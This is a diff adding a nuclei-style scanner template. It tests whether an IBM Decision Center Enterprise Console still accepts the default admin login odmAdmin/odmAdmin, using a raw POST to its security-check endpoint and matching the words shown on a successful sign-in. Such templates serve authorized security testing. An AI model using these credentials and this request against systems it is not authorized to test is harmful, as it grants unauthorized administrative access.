@@ -1,0 +1,42 @@
+id: ibm-dcec-default-login
+name: IBM Decision Center Enterprise Console - Default Login
+author: DhiyaneshDK
+severity: high
+tags:
+- ibm
+- default-login
+- decision-center
+- vuln
+- nuclei
+references:
+- https://www.ibm.com/docs/en/odm/8.5.1?topic=console-tutorial-getting-started-decision-center-enterprise
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /teamserver/j_security_check HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    j_username={{username}}&j_password={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - odmAdmin
+    password:
+    - odmAdmin
+  redirects: true
+  max-redirects: 3
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - 'Current action:'
+    - Sign Out
+  - type: status
+    status:
+    - 200
